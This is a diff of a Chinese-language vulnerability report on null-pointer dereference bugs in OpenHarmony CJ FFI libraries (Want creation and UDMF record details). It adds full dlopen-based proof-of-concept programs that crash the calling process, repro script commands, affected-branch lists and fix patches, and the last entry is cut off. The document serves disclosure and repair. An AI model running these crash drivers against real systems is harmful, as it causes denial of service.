@@ -6470,74 +10158,207 @@ if (key.size > 0 && key.head == nullptr) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/ability/ability_runtime（CJ Ability FFI 库 libcj_ability_ffi.z.so） |
-| 源码文件 | frameworks/cj/ffi/cj_want_ffi.cpp |
-| 关键行号 | `FFICJWantCreateWithWantInfo` L132-149（L140 cast、L141 `want->SetElement(*element)`）；`FFICJWantCreateWithWantInfoV2` L151-174（L159-160 同形）；结构定义 `cj_want_ffi.h:29-37,63-64` |
-| CVE 编号 | （新发现；master 9e413b4d 仍无修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | CJ FFI 导出函数将 `CJWantParams.elementName` 直接 `reinterpret_cast` 为 `ElementName*` 并解引用 `SetElement(*element)`，未判空；传 `elementName=NULL` 的零初始化参数即触发空指针解引用（真库 SIGSEGV，返回地址符号化到 cj_want_ffi.cpp:142，run_exit=139） |
+| 组件 | foundation/ability/ability_runtime |
+| 源码文件 | foundation/ability/ability_runtime/frameworks/cj/ffi/cj_want_ffi.cpp:132-149（FFICJWantCreateWithWantInfo：L140 cast、L141 SetElement(*element) 无判空） |
+| 关键行号 | [132, 174] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// cj_want_ffi.cpp L132-142（V2 位于 L151-160）
+> 源码片段（`foundation/ability/ability_runtime/frameworks/cj/ffi/cj_want_ffi.cpp:132-149（FFICJWantCreateWithWantInfo：L140 cast、L141 SetElement(*element) 无判空）` 关键行号 [132, 174]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    return result;
+}
+
+// Attention: The function does not handle entities.
 WantHandle FFICJWantCreateWithWantInfo(CJWantParams params)
 {
     Want* want = new (std::nothrow) Want();
-    ...
+    if (want == nullptr) {
+        TAG_LOGE(AAFwkTag::DEFAULT, "null want");
+        return nullptr;
+    }
+
     auto element = reinterpret_cast<ElementName*>(params.elementName);
-    want->SetElement(*element);          // elementName == nullptr 时解引用空指针
+    want->SetElement(*element);
+    want->SetFlags(params.flags);
+    want->SetUri(params.uri);
+    want->SetAction(params.action);
+    want->SetType(params.wantType);
+    want->SetParams(OHOS::AAFwk::WantParamWrapper::ParseWantParamsWithBrackets(params.parameters));
+
+    return want;
+}
+
+WantHandle FFICJWantCreateWithWantInfoV2(CJWantParamsV2 params)
+{
+    Want* want = new (std::nothrow) Want();
+
 ```
 
 ### 2. 漏洞详细描述
 
-`FFICJWantCreateWithWantInfo`（与 V2）是 `libcj_ability_ffi.z.so` 导出的 C 接口，接收按值传入的 `CJWantParams`（字段 `ElementNameHandle elementName` 等）。函数分配 `Want` 后把 `params.elementName` 直接 `reinterpret_cast<ElementName*>` 并调用 `want->SetElement(*element)`，全程不检查句柄是否为空。传零初始化 `CJWantParams`（`elementName=NULL`，其余 `uri/action/wantType/parameters` 置为空串、`flags=0`）时，`SetElement` 对空 `ElementName` 做 `std::string` 拷贝，崩溃于 libc++ `basic_string::__grow_by_and_replace`；gdb 栈上返回地址映射回 `libcj_ability_ffi.z.so` 的 `FFICJWantCreateWithWantInfo.cfi`（`cj_want_ffi.cpp:142`），并可见 `libwant.z.so` 的 `ElementName::GetBundleNameRef`。V2 在 L159-160 同形。
+FFICJWantCreateWithWantInfo 取得 CJWantParams 后未检查 elementName：L140 `auto element = reinterpret_cast<ElementName*>(params.elementName);`、L141 `want->SetElement(*element);`；elementName=NULL 时解引用空 ElementName，在 std::string 拷贝构造（libc++）内 SIGSEGV（真库 gdb 崩溃 PC 在 libc++.so，栈返回地址落 libcj_ability_ffi 0x27ac9 = cj_want_ffi.cpp:142，libwant 0x86c9d = ElementName::GetBundleNameRef）。V2（L151-160）同形。传入零初始化 CJWantParams（uri/action/wantType/parameters 为空串、elementName=NULL）即可触发；对照使用 FFICJElementNameCreateWithContent 构造的合法句柄正常返回 WantHandle。
 
-**前置条件（如实说明）**：与 CJ 数组 head 未判空族同类，需直接向 FFI 导出传入畸形 `CJWantParams`（正常 CJ 运行时创建的 `ElementNameHandle` 非空）；影响限于调用进程，按 CWE-476、Medium 5.5 计。对照使用 `FFICJElementNameCreateWithContent` 构造有效句柄，函数正常返回 `WantHandle`。
+**触发条件**：调用 FFICJWantCreateWithWantInfo 传入 CJWantParams{elementName=nullptr, flags=0, uri="", action="", entities=nullptr, wantType="", parameters="{}"}（零初始化后填合法空串）；对照：elementName 由 FFICJElementNameCreateWithContent("", "com.example.test", "MainAbility", "") 创建有效句柄。
 
-**上游状态**：本地 2026-12-10 快照与 v5.0/v5.1/v6.0/v7.0 均无判空；2026-12-16 复核 gitcode master 9e413b4d 仍无判空（L140-141、L159-160），未见上游修复，修复建议见本报告补丁。
+**影响路径**：FFICJWantCreateWithWantInfo（L132）/ FFICJWantCreateWithWantInfoV2（L151）（CJ_EXPORT，libcj_ability_ffi.z.so 导出）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/ability_cj_want_null_element/poc.c） */
-CJWantParams params = {0};
-params.elementName = NULL;                  /* trigger；control 用 FFICJElementNameCreateWithContent 句柄 */
-params.uri = ""; params.action = ""; params.wantType = ""; params.parameters = "{}";
-create_want(params);                        /* FFICJWantCreateWithWantInfo → SetElement(*nullptr) */
+/* Real-library client for ability_runtime CJ Want FFI null ElementName deref.
+ *
+ * Target: real out/x86_64_virt/ability/ability_runtime/libcj_ability_ffi.z.so
+ * Functions:
+ *   FFICJElementNameCreateWithContent(deviceId,bundleName,abilityName,moduleName)
+ *   FFICJWantCreateWithWantInfo(CJWantParams params) -> WantHandle
+ *
+ * CJWantParams.elementName is cast to AppExecFwk::ElementName* and dereferenced
+ * (`want->SetElement(*element)`) without a null check.  A zero elementName
+ * handle crashes the calling process.
+ *
+ *   ./client <lib> control  -> valid ElementName handle
+ *   ./client <lib> trigger  -> elementName = nullptr
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+struct CJWantParams {
+    void *elementName;
+    uint32_t flags;
+    char *uri;
+    char *action;
+    void *entities;
+    char *wantType;
+    char *parameters;
+};
+
+using CreateElementFn = void *(*)(char *, char *, char *, char *);
+using CreateWantFn = void *(*)(CJWantParams);
+using DeleteElementFn = void (*)(void *);
+using DeleteWantFn = void (*)(void *);
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto create_element = reinterpret_cast<CreateElementFn>(dlsym(h, "FFICJElementNameCreateWithContent"));
+    auto create_want = reinterpret_cast<CreateWantFn>(dlsym(h, "FFICJWantCreateWithWantInfo"));
+    auto delete_element = reinterpret_cast<DeleteElementFn>(dlsym(h, "FFICJElementNameDelete"));
+    auto delete_want = reinterpret_cast<DeleteWantFn>(dlsym(h, "FFICJWantDelete"));
+    if (create_element == nullptr || create_want == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+
+    void *element = nullptr;
+    if (control) {
+        element = create_element(
+            const_cast<char *>(""), const_cast<char *>("com.example.test"),
+            const_cast<char *>("MainAbility"), const_cast<char *>(""));
+        fprintf(stderr, "[run] control valid ElementName handle=%p\n", element);
+        if (element == nullptr) {
+            fprintf(stderr, "[run] element creation failed\n");
+            return 3;
+        }
+    }
+
+    CJWantParams params;
+    (void)memset(&params, 0, sizeof(params));
+    params.elementName = element;
+    params.uri = const_cast<char *>("");
+    params.action = const_cast<char *>("");
+    params.wantType = const_cast<char *>("");
+    params.parameters = const_cast<char *>("{}");
+    fprintf(stderr, "[run] %s FFICJWantCreateWithWantInfo elementName=%p\n",
+        control ? "control" : "trigger", params.elementName);
+    fflush(stderr);
+
+    void *want = create_want(params);
+    fprintf(stderr, "[run] FFICJWantCreateWithWantInfo returned %p\n", want);
+    fflush(stderr);
+    if (want != nullptr && delete_want != nullptr) {
+        delete_want(want);
+    }
+    if (element != nullptr && delete_element != nullptr) {
+        delete_element(element);
+    }
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/ability_cj_want_null_element/poc.c`；脚本 `tools/harness/repro/ability_cj_want_null_element/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_ability_ffi.z.so）**：
-
-```
-trigger: [run] trigger FFICJWantCreateWithWantInfo elementName=0
-         (SIGSEGV) trigger_exit=139
-         gdb: #0 libc++ basic_string::__grow_by_and_replace；栈返回地址 libcj_ability_ffi file offset 0x27ac9
-         llvm-addr2line(lib.unstripped)：FFICJWantCreateWithWantInfo.cfi cj_want_ffi.cpp:142
-         （libwant 0x86c9d = ElementName::GetBundleNameRef, element_name.h:40）
-control: [run] control valid ElementName handle=0x...
-         [run] FFICJWantCreateWithWantInfo returned 0x...，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/ability/ability_runtime/libcj_ability_ffi.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/ability_cj_want_null_element/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/ability_cj_want_null_element/run.sh          # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/ability_cj_want_null_element/run_gdb.sh      # gdb：libcj_ability_ffi 0x27ac9 = cj_want_ffi.cpp:142']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/ability/ability_runtime` 的 `libcj_ability_ffi.z.so`（CJ Want FFI）。
-- **影响功能**：`FFICJWantCreateWithWantInfo` / `FFICJWantCreateWithWantInfoV2`；CJ 侧构造 Want 时调用。
-- **影响版本**：v5.0 / v5.1 / v6.0（仅 V1，L31/L39-40）与 v7.0 / master（V1+V2，L140-141/L159-160）均无判空 → affected；v4.1 无 cj_want_ffi.cpp → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针解引用（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/ability/ability_runtime
+
+**影响的功能模块**：foundation/ability/ability_runtime · frameworks/cj/ffi
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 9e413b4d2f52 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 5 = 运行实证 1 + 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在两个函数分配 `Want` 前判空（补丁见 `cases/ability_cj_want_null_element/patch.diff`，镜像 `patches/ability_cj_want_null_element.patch`）：
+在 FFICJWantCreateWithWantInfo 与 FFICJWantCreateWithWantInfoV2 分配 Want 前检查 `if (params.elementName == nullptr) { TAG_LOGE(AAFwkTag::DEFAULT, "null elementName"); return nullptr; }`（或提供可空 ElementName 语义，不 dereference 空句柄）。补丁见 cases/ability_cj_want_null_element/patch.diff（镜像 patches/ability_cj_want_null_element.patch）。
 
-```cpp
-if (params.elementName == nullptr) {
-    TAG_LOGE(AAFwkTag::DEFAULT, "null elementName");
-    return nullptr;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/ability/ability_runtime/frameworks/cj/ffi/cj_want_ffi.cpp
++++ b/foundation/ability/ability_runtime/frameworks/cj/ffi/cj_want_ffi.cpp
+@@ -131,6 +131,10 @@
+ // Attention: The function does not handle entities.
+ WantHandle FFICJWantCreateWithWantInfo(CJWantParams params)
+ {
++    if (params.elementName == nullptr) {
++        TAG_LOGE(AAFwkTag::DEFAULT, "null elementName");
++        return nullptr;
++    }
+     Want* want = new (std::nothrow) Want();
+     if (want == nullptr) {
+         TAG_LOGE(AAFwkTag::DEFAULT, "null want");
+@@ -150,6 +154,10 @@
+ 
+ WantHandle FFICJWantCreateWithWantInfoV2(CJWantParamsV2 params)
+ {
++    if (params.elementName == nullptr) {
++        TAG_LOGE(AAFwkTag::DEFAULT, "null elementName");
++        return nullptr;
++    }
+     Want* want = new (std::nothrow) Want();
+     if (want == nullptr) {
+         TAG_LOGE(AAFwkTag::DEFAULT, "null want");
+
 ```
 
 ---
@@ -6548,76 +10369,224 @@ if (params.elementName == nullptr) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/distributeddatamgr/udmf（CJ FFI 库 libcj_unified_data_channel_ffi.z.so） |
-| 源码文件 | interfaces/cj/src/unified_record_ffi.cpp |
-| 关键行号 | `FfiUDMFFileSetDetails` L109-128（L111 size 相等检查、L121-125 `head[i]` 循环）；`FfiUDMFTextSetDetails` L183-202（L195-199 同形）；结构 `unified_record_impl.h:25-28`（CRecord） |
-| CVE 编号 | （新发现；master 770f3433 仍无修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | File/Text SetDetails 仅校验 keys.size==values.size，未检查 CArrString.head；合法 record id 下传 keys/values 均 {head=NULL,size=1} 即 `std::string{record.keys.head[i]}` 空指针解引用（真库 SIGSEGV，unified_record_ffi.cpp:122，run_exit=139），影响限调用进程 |
+| 组件 | foundation/distributeddatamgr/udmf |
+| 源码文件 | foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp:109-128（FfiUDMFFileSetDetails：L111 size 校验、L121-125 head[i] 循环未判空） |
+| 关键行号 | [109, 202] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
+> 源码片段（`foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp:109-128（FfiUDMFFileSetDetails：L111 size 校验、L121-125 head[i] 循环未判空）` 关键行号 [109, 202]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    }
+    return instance->GetFileDetails();
+}
+
 int64_t FfiUDMFFileSetDetails(int64_t id, CRecord record)
 {
-    if (record.keys.size != record.values.size) { ... }          // L111 仅比较 size
+    if (record.keys.size != record.values.size) {
+        LOGE("Param error. The number of key and value mismatch.");
+        return ERR_INIT_FAILED;
+    }
     auto instance = FFIData::GetData<CUnifiedRecord>(id);
-    ...
+    if (instance == nullptr) {
+        LOGE("Get unifiedRecord failed. Instance is null.");
+        return ERR_INIT_FAILED;
+    }
+    std::map<std::string, std::string> details;
     for (int64_t i = 0; i < record.keys.size; i++) {
-        std::string key{record.keys.head[i]};                    // L122 head 未判空
+        std::string key{record.keys.head[i]};
         std::string value{record.values.head[i]};
         details[key] = value;
     }
+    instance->SetFileDetails(details);
+    return NO_ERROR;
+}
+
+char *FfiUDMFImageGetImageUri(int64_t id)
+{
+    auto instance = FFIData::GetData<CUnifiedRecord>(id);
+
 ```
 
 ### 2. 漏洞详细描述
 
-`FfiUDMFFileSetDetails` 与 `FfiUDMFTextSetDetails` 接收按值传入的 `CRecord`（两个 `CArrString{char** head; int64_t size;}`）。两函数只比较 `keys.size` 与 `values.size`，在取得合法 `CUnifiedRecord` 后直接以 `size` 为边界访问 `keys.head[i]` 与 `values.head[i]`，对 `head == nullptr` 无任何校验；`head` 为空的非空数组在第一次迭代即解引用空指针。`FfiUDMFFileSetDetails` 的 L122 先执行 `std::string key{record.keys.head[i]}`，真库实测在此触发 SIGSEGV。
+FfiUDMFFileSetDetails 仅检查 record.keys.size == record.values.size（L111），随后在 L121-125 循环 `std::string key{record.keys.head[i]}; std::string value{record.values.head[i]};`，未校验 keys.head/values.head 是否为空；传 {NULL,1}/{NULL,1} 时第一个元素即解引用空指针。FfiUDMFTextSetDetails（L183-202）同形。上游 master 仍同形无修复。
 
-**前置条件（如实说明）**：`CRecord` 由 CJ 调用方填充，正常编译器生成的数组 head 非空；本条属于 CJ FFI 数组结构体 `{head,size}` 信任边界缺陷（与本案族 UDMF/IPC/KV 等 head 未判空同类），需直接以畸形 `CRecord` 调用导出。影响限于调用进程，按 CWE-476、Medium 5.5 计。
+**触发条件**：先用 FfiUDMFUnifiedRecordConstructorwithOnlyType("general.file") 取得合法 CUnifiedRecord id（返回 1）；再调用 FfiUDMFFileSetDetails(id, CRecord{keys={nullptr,1}, values={nullptr,1}})。对照：keys={"k"}, values={"v"} 返回 0。
 
-**上游状态**：v6.0/v7.0/master 同形；2026-12-16 复核 master 770f3433 仍无 head 判空，未见上游修复。
+**影响路径**：FfiUDMFFileSetDetails（L109）/ FfiUDMFTextSetDetails（L183）；记录 id 经 FfiUDMFUnifiedRecordConstructorwithOnlyType 获取
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/udmf_record_details_null_head/poc.c） */
-int64_t id = ctor_with_type("general.file");          /* FfiUDMFUnifiedRecordConstructorwithOnlyType -> 1 */
-CRecord record = { { nullptr, 1 }, { nullptr, 1 } };  /* keys/values head=NULL, size=1 */
-FfiUDMFFileSetDetails(id, record);                    /* unified_record_ffi.cpp:122 SEGV */
+/* Real-library client for UDMF CJ FFI CRecord details null-head deref.
+ *
+ * Target: real out/x86_64_virt/distributeddatamgr/udmf/libcj_unified_data_channel_ffi.z.so
+ * Functions:
+ *   FfiUDMFUnifiedRecordConstructor() -> int64_t id
+ *   FfiUDMFFileSetDetails(int64_t id, CRecord record) / FfiUDMFTextSetDetails
+ *
+ * Both functions only compare keys.size and values.size, then loop
+ *   std::string key{record.keys.head[i]}; std::string value{record.values.head[i]};
+ * without checking head.  CRecord{keys={nullptr,1}, values={nullptr,1}} dereferences
+ * a null pointer inside the loop.
+ *
+ *   ./client <lib> control  -> keys={"k"}, values={"v"}
+ *   ./client <lib> trigger  -> keys={nullptr,1}, values={nullptr,1}
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+struct CArrString {
+    char **head;
+    int64_t size;
+};
+struct CRecord {
+    CArrString keys;
+    CArrString values;
+};
+
+using CtorFn = int64_t (*)();
+using CtorTypeFn = int64_t (*)(const char *);
+using SetDetailsFn = int64_t (*)(int64_t, CRecord);
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto ctor = reinterpret_cast<CtorFn>(dlsym(h, "FfiUDMFUnifiedRecordConstructor"));
+    auto ctor_type = reinterpret_cast<CtorTypeFn>(dlsym(h, "FfiUDMFUnifiedRecordConstructorwithOnlyType"));
+    auto set_details = reinterpret_cast<SetDetailsFn>(dlsym(h, "FfiUDMFFileSetDetails"));
+    if (ctor_type == nullptr || set_details == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+    char type[] = "general.file";
+    int64_t id = ctor_type(type);
+    fprintf(stderr, "[run] FfiUDMFUnifiedRecordConstructorwithOnlyType(\"general.file\") -> id=%lld\n", static_cast<long long>(id));
+    if (id < 0) {
+        fprintf(stderr, "[run] constructor failed\n");
+        return 3;
+    }
+
+    char *keys[] = { const_cast<char *>("k") };
+    char *values[] = { const_cast<char *>("v") };
+    CRecord record;
+    if (control) {
+        record.keys = { keys, 1 };
+        record.values = { values, 1 };
+    } else {
+        record.keys = { nullptr, 1 };
+        record.values = { nullptr, 1 };
+    }
+    fprintf(stderr, "[run] %s FileSetDetails keys.head=%p keys.size=%lld values.head=%p values.size=%lld\n",
+        control ? "control" : "trigger", static_cast<void *>(record.keys.head),
+        static_cast<long long>(record.keys.size), static_cast<void *>(record.values.head),
+        static_cast<long long>(record.values.size));
+    fflush(stderr);
+    int64_t ret = set_details(id, record);
+    fprintf(stderr, "[run] FfiUDMFFileSetDetails returned %lld\n", static_cast<long long>(ret));
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/udmf_record_details_null_head/poc.c`；脚本 `tools/harness/repro/udmf_record_details_null_head/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_unified_data_channel_ffi.z.so）**：
-
-```
-trigger: [run] FfiUDMFUnifiedRecordConstructorwithOnlyType("general.file") -> id=1
-         [run] trigger FileSetDetails keys.head=0 keys.size=1 values.head=0 values.size=1
-         (SIGSEGV) trigger_exit=139
-         gdb: pc -> libcj_unified_data_channel_ffi.z.so file offset 0x1c681
-         llvm-addr2line(lib.unstripped)：FfiUDMFFileSetDetails.cfi unified_record_ffi.cpp:122
-control: [run] control FileSetDetails keys.head=0x... keys.size=1 values.head=0x... values.size=1
-         [run] FfiUDMFFileSetDetails returned 0，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/distributeddatamgr/udmf/libcj_unified_data_channel_ffi.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/udmf_record_details_null_head/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/udmf_record_details_null_head/run.sh          # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/udmf_record_details_null_head/run_gdb.sh      # gdb：libcj_unified_data_channel_ffi 0x1c681 = unified_record_ffi.cpp:122']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/distributeddatamgr/udmf` 的 `libcj_unified_data_channel_ffi.z.so`。
-- **影响功能**：`FfiUDMFFileSetDetails` / `FfiUDMFTextSetDetails`（CJ UDMF 文件/文本记录详情设置）。
-- **影响版本**：v6.0 / v7.0 / master（770f3433）含该两函数且无 head 判空 → affected；v4.1 / v5.0 无 unified_record_ffi.cpp、v5.1 尚未引入 CRecord 详情 FFI → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针解引用（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/distributeddatamgr/udmf
+
+**影响的功能模块**：foundation/distributeddatamgr/udmf · interfaces/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 770f34338d05 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 3 = 运行实证 1 + 符号探测 2；not_affected 3；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 size 一致性校验后增加 head 判空，并在循环内对 key/value 元素判空（补丁 `cases/udmf_record_details_null_head/patch.diff`，镜像 `patches/udmf_record_details_null_head.patch`）：
+在 FfiUDMFFileSetDetails / FfiUDMFTextSetDetails 的 size 一致性校验之后增加 `if ((record.keys.size > 0 && record.keys.head == nullptr) || (record.values.size > 0 && record.values.head == nullptr)) return ERR_INIT_FAILED;`，并在循环内对 record.keys.head[i] / record.values.head[i] 判空。补丁见 cases/udmf_record_details_null_head/patch.diff（镜像 patches/udmf_record_details_null_head.patch）。
 
-```cpp
-if ((record.keys.size > 0 && record.keys.head == nullptr) ||
-    (record.values.size > 0 && record.values.head == nullptr)) {
-    return ERR_INIT_FAILED;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp
++++ b/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp
+@@ -112,6 +112,11 @@
+         LOGE("Param error. The number of key and value mismatch.");
+         return ERR_INIT_FAILED;
+     }
++    if ((record.keys.size > 0 && record.keys.head == nullptr) ||
++        (record.values.size > 0 && record.values.head == nullptr)) {
++        LOGE("Param error. The key or value array head is nullptr.");
++        return ERR_INIT_FAILED;
++    }
+     auto instance = FFIData::GetData<CUnifiedRecord>(id);
+     if (instance == nullptr) {
+         LOGE("Get unifiedRecord failed. Instance is null.");
+@@ -119,6 +124,10 @@
+     }
+     std::map<std::string, std::string> details;
+     for (int64_t i = 0; i < record.keys.size; i++) {
++        if (record.keys.head[i] == nullptr || record.values.head[i] == nullptr) {
++            LOGE("Param error. The key or value is nullptr.");
++            return ERR_INIT_FAILED;
++        }
+         std::string key{record.keys.head[i]};
+         std::string value{record.values.head[i]};
+         details[key] = value;
+@@ -186,6 +195,11 @@
+         LOGE("Param error. The number of key and value mismatch.");
+         return ERR_INIT_FAILED;
+     }
++    if ((record.keys.size > 0 && record.keys.head == nullptr) ||
++        (record.values.size > 0 && record.values.head == nullptr)) {
++        LOGE("Param error. The key or value array head is nullptr.");
++        return ERR_INIT_FAILED;
++    }
+     auto instance = FFIData::GetData<CUnifiedRecord>(id);
+     if (instance == nullptr) {
+         LOGE("Get unifiedRecord failed. Instance is null.");
+@@ -193,6 +207,10 @@
+     }
+     std::map<std::string, std::string> details;
+     for (int64_t i = 0; i < record.keys.size; i++) {
++        if (record.keys.head[i] == nullptr || record.values.head[i] == nullptr) {
++            LOGE("Param error. The key or value is nullptr.");
++            return ERR_INIT_FAILED;
++        }
+         std::string key{record.keys.head[i]};
+         std::string value{record.values.head[i]};
+         details[key] = value;
+
 ```
 
 ---
@@ -6628,80 +10597,186 @@ if ((record.keys.size > 0 && record.keys.head == nullptr) ||
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/distributeddatamgr/udmf（CJ FFI 库 libcj_unified_data_channel_ffi.z.so） |
-| 源码文件 | interfaces/cj/src/unified_record_ffi.cpp；interfaces/cj/src/unified_record_impl.cpp |
-| 关键行号 | `FfiUDMFUnifiedRecordConstructorwithOnlyType` L41-48；`FfiUDMFUnifiedRecordGetType` L59-66；`CUnifiedRecord::CUnifiedRecord(const char*)` impl L161-166（!type 仅 LOGE return）；`CUnifiedRecord::GetType` impl L243-247（L245 解引用 unifiedRecord_） |
-| CVE 编号 | （新发现；master 770f3433 仍无修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | null type 构造仅记录日志后返回，unifiedRecord_ 保持空 shared_ptr，但 FFI 仍返回合法 id；随后 GetType 执行 `unifiedRecord_->GetType()` 空指针解引用（真库 SIGSEGV，unified_record_impl.cpp:245，run_exit=139），影响限调用进程 |
+| 组件 | foundation/distributeddatamgr/udmf |
+| 源码文件 | foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp:41-48,59-66（withOnlyType 返回 id；GetType 直接调 instance->GetType()） |
+| 关键行号 | [41, 66] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// unified_record_ffi.cpp L41-47
+> 源码片段（`foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp:41-48,59-66（withOnlyType 返回 id；GetType 直接调 instance->GetType()）` 关键行号 [41, 66]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    }
+    return nativeCJUnifiedRecord->GetID();
+}
+
 int64_t FfiUDMFUnifiedRecordConstructorwithOnlyType(const char *type)
 {
     auto nativeCJUnifiedRecord = FFIData::Create<CUnifiedRecord>(type);
-    ...
+    if (nativeCJUnifiedRecord == nullptr) {
+        return -1;
+    }
     return nativeCJUnifiedRecord->GetID();
 }
-// unified_record_impl.cpp L161-166, L243-246
-CUnifiedRecord::CUnifiedRecord(const char *type)
+
+int64_t FfiUDMFUnifiedRecordConstructorwithType(const char *type, CJValueType value)
 {
-    if (!type) { LOGE("...type is null."); return; }   // unifiedRecord_ 保持空
-    ...
-}
-char *CUnifiedRecord::GetType()
-{
-    std::string ret = UtdUtils::GetUtdIdFromUtdEnum(this->unifiedRecord_->GetType()); // L245
+    auto nativeCJUnifiedRecord = FFIData::Create<CUnifiedRecord>(type, value);
+
 ```
 
 ### 2. 漏洞详细描述
 
